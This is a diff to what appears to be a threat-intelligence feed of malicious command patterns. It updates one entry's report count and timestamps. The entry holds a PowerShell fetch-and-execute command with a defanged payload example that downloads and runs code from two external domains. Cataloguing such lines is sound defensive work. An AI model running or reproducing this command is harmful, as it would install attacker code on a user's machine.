@@ -869,14 +869,15 @@
   {
     "Pattern": "iwr <URL> -UseBasicParsing | Out-Null;iex(irm <URL>);exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 4,
+    "ReportCount": 5,
     "FirstSeen": "2026-12-12T09:53:37.989000+00:00",
-    "LastSeen": "2026-12-13T08:01:50.064000+00:00",
+    "LastSeen": "2026-12-13T14:09:25.638000+00:00",
     "ReportIds": [
       "cmxk8m35c079g0oml37l900v8",
       "cmxkjtmiv07c70omlzt30433v",
       "cmxligdsb07sv0omlxvic1cs7",
-      "cmxlk25y907zj0omlaa0q4h6h"
+      "cmxlk25y907zj0omlaa0q4h6h",
+      "cmxlx6w7008qc0omlgy9fd9f3"
     ],
     "PayloadExamples": [
       "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit"
